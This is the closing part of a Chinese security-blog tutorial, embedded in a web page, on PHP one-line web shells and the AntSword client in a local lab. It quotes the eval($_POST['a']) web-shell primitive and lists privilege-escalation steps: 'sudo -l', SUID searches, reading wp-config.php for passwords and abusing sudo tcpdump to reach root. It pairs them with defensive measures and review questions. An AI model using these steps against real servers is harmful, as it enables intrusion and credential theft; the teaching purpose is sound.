+<tr>
+<td>404</td>
+<td>路径错</td>
+<td>用上传页返回的路径，别自己拼</td>
+</tr>
+<tr>
+<td>返回 PHP 源码</td>
+<td>服务器没解析 PHP</td>
+<td>目录未启用 PHP 处理器</td>
+</tr>
+<tr>
+<td><code>Warning: eval()&#39;d code</code></td>
+<td>代码有语法错误</td>
+<td>先用 curl 发一句 <code>echo 1;</code> 试通</td>
+</tr>
+</tbody></table>
+<h2 id="九、边界与下一步：提权"><a href="#九、边界与下一步：提权" class="headerlink" title="九、边界与下一步：提权"></a>九、边界与下一步：提权</h2><p>WebShell 的权限天花板是 <code>www-data</code>，它读不了 <code>/root</code>、改不了 <code>/etc/shadow</code>。所以真实渗透里，拿到 shell 只是”立足”，下一步是<strong>提权</strong>——从”配置疏忽”里找落差：</p>
+<ul>
+<li><code>sudo -l</code>：有没有免密可执行的程序（如 <code>tcpdump -z</code> 可执行命令）</li>
+<li><code>find / -perm -4000</code>：有没有配置错误的 SUID 程序</li>
+<li>可写的计划任务、可写的服务配置、可读的配置文件（数据库口令常在里面）</li>
+</ul>
+<p>这也是上一章 WebDeveloper 靶机的路径：<strong>读 <code>wp-config.php</code> 拿口令 → SSH 登录 → 滥用 <code>sudo tcpdump</code> → root</strong>。全程没有内核漏洞，全是配置问题。</p>
+<h2 id="十、防守方视角"><a href="#十、防守方视角" class="headerlink" title="十、防守方视角"></a>十、防守方视角</h2><table>
+<thead>
+<tr>
+<th>环节</th>
+<th>措施</th>
+<th>为什么有效</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>写入</td>
+<td>上传白名单、重命名、内容校验</td>
+<td>不让文件进可执行目录</td>
+</tr>
+<tr>
+<td>执行</td>
+<td>上传目录 <code>php_admin_flag engine off</code></td>
+<td><strong>写进去也不执行</strong>——最根本的一环</td>
+</tr>
+<tr>
+<td>数据→代码</td>
+<td>禁用 <code>eval/assert</code>，<code>disable_functions</code></td>
+<td>断掉”参数变代码”的原语</td>
+</tr>
+<tr>
+<td>权限</td>
+<td>Web 进程最小权限、容器、只读挂载</td>
+<td>即使 RCE，能碰的也有限</td>
+</tr>
+<tr>
+<td>检测</td>
+<td>文件完整性监控 + POST 特征</td>
+<td>抓”新出现的 .php”和”base64 大包”</td>
+</tr>
+</tbody></table>
+<p>其中”上传目录禁止执行”性价比最高：它不依赖识别木马长什么样，直接否定”文件即程序”这个前提。</p>
+<h2 id="十一、自测五问"><a href="#十一、自测五问" class="headerlink" title="十一、自测五问"></a>十一、自测五问</h2><ol>
+<li>为什么把 <code>.php</code> 上传到网站目录，等于”部署了一个程序”？</li>
+<li><code>eval($_POST[&#39;a&#39;])</code> 破坏了哪条边界？为什么说参数名就是”连接密码”？</li>
+<li>木马为什么以 <code>www-data</code> 而不是 root 运行？这是谁的设计？</li>
+<li>蚁剑有没有在服务器上”装东西”？它的文件管理功能实际执行了什么？</li>
+<li>如果让你加固这台服务器，最先做哪一件事，为什么？</li>
+</ol>
+<hr>
+<p><strong>一句话总结</strong>：一句话木马的原理不在那九个字符，而在**”文件即程序”的服务器模型<strong>与</strong>“数据被提升为代码”的信任边界**；蚁剑只是把这条链路包装成了图形界面。理解这两点，才算真正理解”远程控制”。</p>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://qwnozxjvbidzzmfu.github.io/cyber-security--blog">Acheron</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://qwnozxjvbidzzmfu.github.io/cyber-security--blog/2026/12/05/%E8%BD%AC%E8%BD%BD%EF%BC%9A%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC%E4%B8%8E%E8%9A%81%E5%89%91/">https://qwnozxjvbidzzmfu.github.io/cyber-security--blog/2026/12/05/%E8%BD%AC%E8%BD%BD%EF%BC%9A%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC%E4%B8%8E%E8%9A%81%E5%89%91/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://qwnozxjvbidzzmfu.github.io/cyber-security--blog" target="_blank">Acheron</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/cyber-security--blog/%E6%A0%87%E7%AD%BE/Web%E5%AE%89%E5%85%A8/">Web安全</a><a class="post-meta__tags" href="/cyber-security--blog/%E6%A0%87%E7%AD%BE/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/">一句话木马</a><a class="post-meta__tags" href="/cyber-security--blog/%E6%A0%87%E7%AD%BE/%E8%9A%81%E5%89%91/">蚁剑</a><a class="post-meta__tags" href="/cyber-security--blog/%E6%A0%87%E7%AD%BE/DVWA/">DVWA</a></div><div class="post-share"><div class="social-share" data-image="/cyber-security--blog/img/Acheron.jpg" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="/cyber-security--blog/pluginsSrc/butterfly-extsrc/sharejs/dist/css/share.min.css?v=1.1.6" media="print" onload="this.media='all'"><script src="/cyber-security--blog/pluginsSrc/butterfly-extsrc/sharejs/dist/js/social-share.min.js?v=1.1.6" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/cyber-security--blog/2026/12/06/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95%EF%BC%9Ach6%E8%BF%9C%E7%A8%8B%E6%8E%A7%E5%88%B6%E7%AC%94%E8%AE%B0/" title="网络渗透测试：ch6 远程控制笔记"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">网络渗透测试：ch6 远程控制笔记</div></div><div class="info-2"><div class="info-item-1"> 🔥授权声明  所有操作只发生在自己电脑上的虚拟网段内。对未授权目标使用这些技术属于违法行为。   1.远程控制是怎么回事课件的引例是笑脸漏洞：靶机上的 VSFTPD v2.3.4 被渗透后，6200 端口变成后门——连上去输入的内容直接被当作 shell 命令执行。小入口 → 远程控制（漏洞原理见上一篇笑脸漏洞检测 PoC）。 利用漏洞的效果由浅到深分三种：让服务崩溃（拒绝服务）→ 在目标上执行某个程序 → 直接控制目标系统。远程控制本身是中性技术：TeamViewer、QQ 远程协助、实验室上课系统是授权的”好”远控；后门、木马是未授权的”坏”远控。 2.正向连接与反向连接正向：黑客（客户端）先主动连接木马（服务端）。  缺点：目标在内网时连不进去——内网机器没有公网 IP，NAT 只维护”主动发出去”的连接映射；防火墙默认拦入站、放行出站，正向恰好是从外往里连。 反向：木马主动回连黑客。课件例子：诱使 Rebecca 下载运行 server.EXE，程序里已配置好黑客 Yuri 的 IP 和端口，运行后主动连出去，Yuri 获得完全控制。     对比项 正向 反向   ...</div></div></div></a><a class="pagination-related" href="/cyber-security--blog/2026/11/27/XSS%E7%AC%94%E8%AE%B0/" title="XSS（跨站脚本攻击）笔记"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">XSS（跨站脚本攻击）笔记</div></div><div class="info-2"><div class="info-item-1">XSS（跨站脚本攻击）分为三种类型：反射型（Reflected）、存储型（Stored） 和 基于 DOM 的（DOM-based）。 反射型 XSS它是最简单的跨站脚本类型。恶意代码放在 URL 参数里，当应用程序在 HTTP 请求中接收数据、并以不安全的方式把数据直接包含在即时响应中时，就会产生这种漏洞；受害者点开构造好的恶意链接就会触发。例如：   在搜索框中输入 JavaScript 脚本： 1&lt;script&gt;alert(1)&lt;/script&gt;  这段代码拆开看：  &lt;script&gt; 是 HTML 标签，告诉浏览器接下来的内容是 JS 脚本，请执行； alert(1) 是 JS 的内置函数，作用是弹出一个弹窗，内容是 1； &lt;/script&gt; 是脚本结束标签，告诉浏览器 JS 代码到此为止。  将这样一段代码放入搜索框。如果服务器拿到搜索参数的值不做任何处理，直接塞回返回的 HTML 页面中，就会出现：   可以看到浏览器成功把这段代码执行了。 存储型 XSS恶意代码存到服务器数据库，任何人访问这个页面都会触发，不用骗用户点...</div></div></div></a></nav></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/cyber-security--blog/img/Acheron.jpg" onerror="this.onerror=null;this.src='/cyber-security--blog/img/friend_404.gif'" alt="avatar"/ loading='lazy'></div><div class="author-info-name">Acheron</div><div class="author-info-description"> </div><div class="site-data"><a href="/cyber-security--blog/%E5%BD%92%E6%A1%A3/"><div class="headline">文章</div><div class="length-num">11</div></a><a href="/cyber-security--blog/%E6%A0%87%E7%AD%BE/"><div class="headline">标签</div><div class="length-num">18</div></a><a href="/cyber-security--blog/%E5%88%86%E7%B1%BB/"><div class="headline">分类</div><div class="length-num">3</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/qwnozxjvbidzzmfu"><i class="fab fa-github"></i><span>Follow Me</span></a><div class="card-info-social-icons"><a class="social-icon" href="https://github.com/qwnozxjvbidzzmfu" target="_blank" title="Github"><i class="fab fa-github" style="color: #24292e;"></i></a></div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%80%E3%80%81%E5%85%88%E9%97%AE%E4%B8%80%E4%B8%AA%E9%97%AE%E9%A2%98"><span class="toc-number">1.</span> <span class="toc-text">一、先问一个问题</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%BA%8C%E3%80%81%E5%89%8D%E7%BD%AE%EF%BC%9A%E4%B8%80%E6%AC%A1%E8%AF%B7%E6%B1%82%E5%9C%A8%E6%9C%8D%E5%8A%A1%E7%AB%AF%E8%B5%B0%E4%BA%86%E5%93%AA%E6%9D%A1%E8%B7%AF"><span class="toc-number">2.</span> <span class="toc-text">二、前置：一次请求在服务端走了哪条路</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%89%E3%80%81%E6%A0%B8%E5%BF%83%EF%BC%9Aeval-%E6%89%93%E7%A0%B4%E4%BA%86%E2%80%9D%E6%95%B0%E6%8D%AE-%E4%BB%A3%E7%A0%81%E2%80%9D%E7%9A%84%E8%BE%B9%E7%95%8C"><span class="toc-number">3.</span> <span class="toc-text">三、核心：eval 打破了”数据 &#x2F; 代码”的边界</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%9B%9B%E3%80%81%E6%9C%A8%E9%A9%AC%E6%88%90%E7%AB%8B%E7%9A%84%E4%B8%89%E4%B8%AA%E6%9D%A1%E4%BB%B6"><span class="toc-number">4.</span> <span class="toc-text">四、木马成立的三个条件</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%BA%94%E3%80%81%E6%89%A7%E8%A1%8C%E8%BA%AB%E4%BB%BD%EF%BC%9Awww-data-%E6%98%AF%E4%BB%8E%E5%93%AA%E6%9D%A5%E7%9A%84"><span class="toc-number">5.</span> <span class="toc-text">五、执行身份：www-data 是从哪来的</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%85%AD%E3%80%81%E8%9A%81%E5%89%91%E4%B8%8D%E6%98%AF%E8%BF%9C%E6%8E%A7%EF%BC%8C%E5%AE%83%E6%98%AF%E2%80%9DPHP-%E4%BB%A3%E7%A0%81%E7%94%9F%E6%88%90%E5%99%A8%E2%80%9D"><span class="toc-number">6.</span> <span class="toc-text">六、蚁剑不是远控，它是”PHP 代码生成器”</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%83%E3%80%81%E5%AE%9E%E6%93%8D%E8%AE%B0%E5%BD%95%EF%BC%88%E6%9C%AC%E6%9C%BA%E9%9D%B6%E5%9C%BA%EF%BC%89"><span class="toc-number">7.</span> <span class="toc-text">七、实操记录（本机靶场）</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1-%E5%86%99%E9%A9%AC"><span class="toc-number">7.1.</span> <span class="toc-text">1. 写马</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-%E4%B8%8A%E4%BC%A0%E5%B9%B6%E9%AA%8C%E8%AF%81"><span class="toc-number">7.2.</span> <span class="toc-text">2. 上传并验证</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3-%E8%9A%81%E5%89%91%E8%BF%9E%E6%8E%A5"><span class="toc-number">7.3.</span> <span class="toc-text">3. 蚁剑连接</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#4-%E8%99%9A%E6%8B%9F%E7%BB%88%E7%AB%AF%E9%AA%8C%E8%AF%81%E8%BA%AB%E4%BB%BD"><span class="toc-number">7.4.</span> <span class="toc-text">4. 虚拟终端验证身份</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%85%AB%E3%80%81%E8%BF%9E%E4%B8%8D%E4%B8%8A%E6%97%B6%E6%80%8E%E4%B9%88%E6%8E%92%E6%9F%A5"><span class="toc-number">8.</span> <span class="toc-text">八、连不上时怎么排查</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B9%9D%E3%80%81%E8%BE%B9%E7%95%8C%E4%B8%8E%E4%B8%8B%E4%B8%80%E6%AD%A5%EF%BC%9A%E6%8F%90%E6%9D%83"><span class="toc-number">9.</span> <span class="toc-text">九、边界与下一步：提权</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%8D%81%E3%80%81%E9%98%B2%E5%AE%88%E6%96%B9%E8%A7%86%E8%A7%92"><span class="toc-number">10.</span> <span class="toc-text">十、防守方视角</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%8D%81%E4%B8%80%E3%80%81%E8%87%AA%E6%B5%8B%E4%BA%94%E9%97%AE"><span class="toc-number">11.</span> <span class="toc-text">十一、自测五问</span></a></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/cyber-security--blog/2026/12/06/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95%EF%BC%9Ach6%E8%BF%9C%E7%A8%8B%E6%8E%A7%E5%88%B6%E7%AC%94%E8%AE%B0/" title="网络渗透测试：ch6 远程控制笔记">网络渗透测试：ch6 远程控制笔记</a><time datetime="2026-12-06T06:40:00.000Z" title="发表于 2026-12-06 14:40:00">2026-12-06</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/cyber-security--blog/2026/12/05/%E8%BD%AC%E8%BD%BD%EF%BC%9A%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC%E4%B8%8E%E8%9A%81%E5%89%91/" title="一句话木马与蚁剑：一个文件为什么能控制一台服务器（转载）">一句话木马与蚁剑：一个文件为什么能控制一台服务器（转载）</a><time datetime="2026-12-05T07:58:00.000Z" title="发表于 2026-12-05 15:58:00">2026-12-05</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/cyber-security--blog/2026/11/27/XSS%E7%AC%94%E8%AE%B0/" title="XSS（跨站脚本攻击）笔记">XSS（跨站脚本攻击）笔记</a><time datetime="2026-11-27T08:51:31.000Z" title="发表于 2026-11-27 16:51:31">2026-11-27</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/cyber-security--blog/2026/11/09/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95%E4%BD%9C%E4%B8%9A%EF%BC%9A%E4%BD%BF%E7%94%A8MSF%E5%AF%B9%E8%BD%AF%E4%BB%B6%E5%8F%91%E8%B5%B7%E6%94%BB%E5%87%BB/" title="网络渗透测试作业：使用 MSF 对软件发起攻击">网络渗透测试作业：使用 MSF 对软件发起攻击</a><time datetime="2026-11-09T10:03:55.000Z" title="发表于 2026-11-09 18:03:55">2026-11-09</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/cyber-security--blog/2026/11/08/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95%E4%BD%9C%E4%B8%9A%EF%BC%9AEasy%20File%20Sharing%20Web%20Server%20%E8%BF%9C%E7%A8%8B%E6%BA%A2%E5%87%BA%E5%A4%8D%E7%8E%B0/" title="网络渗透测试作业：Easy File Sharing Web Server 远程溢出复现">网络渗透测试作业：Easy File Sharing Web Server 远程溢出复现</a><time datetime="2026-11-08T09:25:00.000Z" title="发表于 2026-11-08 17:25:00">2026-11-08</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2025 - 2026 By Acheron</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 7.3.0</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.7.0</a></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/cyber-security--blog/js/utils.js?v=5.7.0"></script><script src="/cyber-security--blog/js/main.js?v=5.7.0"></script><div class="js-pjax"></div><script>(function(){var ids=['site_uv','site_pv','page_pv'];var store={};try{store=JSON.parse(localStorage.getItem('bsz_cache')||'{}')}catch(e){store={}}var uk=location.pathname;function ck(id){return id==='page_pv'?'page_pv:'+uk:id}function el(id){return document.getElementById('busuanzi_value_'+id)}function isNum(e){return !!e&&/^[0-9]+$/.test((e.textContent||'').trim())}function save(){try{localStorage.setItem('bsz_cache',JSON.stringify(store))}catch(e){}}ids.forEach(function(id){var e=el(id);if(e&&!isNum(e)){e.textContent=store[ck(id)]||'—'}});var n=0,t=setInterval(function(){n++;var ch=false;ids.forEach(function(id){var e=el(id);if(isNum(e)){var v=e.textContent.trim();if(store[ck(id)]!==v){store[ck(id)]=v;ch=true}}});if(ch){save()}if(n>=40){clearInterval(t)}},800)})();</script><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div><script src="/cyber-security--blog/%E8%84%9A%E6%9C%AC/%E6%8A%98%E5%8F%A0%E6%A0%87%E9%A2%98.js" defer></script>
+</body></html>
